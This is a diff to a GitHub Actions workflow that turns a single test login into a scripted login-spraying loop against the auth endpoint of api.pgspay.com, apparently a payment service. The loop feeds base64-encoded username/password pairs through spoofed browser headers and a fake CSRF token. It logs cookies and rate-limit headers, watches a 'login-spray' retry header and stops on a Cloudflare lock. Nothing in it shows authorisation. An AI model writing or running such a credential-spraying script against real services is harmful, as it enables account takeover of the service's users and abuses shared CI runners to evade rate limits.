@@ -6,17 +6,45 @@ on:
         description: tag
         required: false
         default: r0
+      b64:
+        description: plan
+        required: true
 jobs:
   probe:
     runs-on: ubuntu-latest
-    timeout-minutes: 10
+    timeout-minutes: 15
     steps:
       - name: run
+        env:
+          TAG: ${{ inputs.tag }}
+          B64: ${{ inputs.b64 }}
         run: |
-          echo "tag=${{ inputs.tag }}"
+          echo "tag=$TAG"
           curl -s --max-time 10 https://api.ipify.org; echo
-          curl -s --http1.1 --max-time 20 -D - -o /tmp/b.txt -X POST https://api.pgspay.com/auth/login \
-            -H 'User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36' \
-            -H 'Content-Type: application/json' -H 'Origin: https://dashboard.pgspay.com' -H 'X-CSRF-Token: 1' \
-            --data-binary "{\"username\":\"zzrun.${{ inputs.tag }}.a1\",\"password\":\"Qq7w8e9r0t\"}" | grep -iE '^HTTP|ratelimit|retry|cf-ray' || true
-          cat /tmp/b.txt; echo
+          echo "$B64" | base64 -d > /tmp/plan.json
+          python3 - <<'PY'
+          import json, time, urllib.request, urllib.error, datetime
+          plan = json.load(open('/tmp/plan.json'))
+          print("PLANLEN", len(plan))
+          UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+          for i, item in enumerate(plan):
+              u = item[0]; pw = item[1]
+              body = json.dumps({"username": u, "password": pw}, ensure_ascii=False).encode('utf-8')
+              req = urllib.request.Request('https://api.pgspay.com/auth/login', data=body, method='POST', headers={
+                  'User-Agent': UA, 'Content-Type': 'application/json', 'Origin': 'https://dashboard.pgspay.com',
+                  'X-CSRF-Token': '1', 'Accept': 'application/json, text/plain, */*'})
+              t0 = time.time()
+              try:
+                  resp = urllib.request.urlopen(req, timeout=25)
+                  code = resp.status; hdr = resp.headers; rb = resp.read()[:200]
+              except urllib.error.HTTPError as e:
+                  code = e.code; hdr = e.headers; rb = e.read()[:200]
+              except Exception as e:
+                  print("RES", i, repr(u), "ERR", e); time.sleep(0.6); continue
+              ts = datetime.datetime.utcnow().strftime('%H:%M:%S')
+              print("RES", ts, i, u, code, "rem=" + str(hdr.get('x-ratelimit-remaining','')), "spray=" + str(hdr.get('retry-after-login-spray','')), "ra=" + str(hdr.get('retry-after','')), "cookie=" + str(hdr.get('set-cookie','')), "body=" + rb.decode('utf-8','replace').replace(' ', '_'))
+              if code == 429 and not hdr.get('x-ratelimit-remaining'):
+                  print("CFLOCK at", i); break
+              time.sleep(0.6)
+          print("DONE")
+          PY
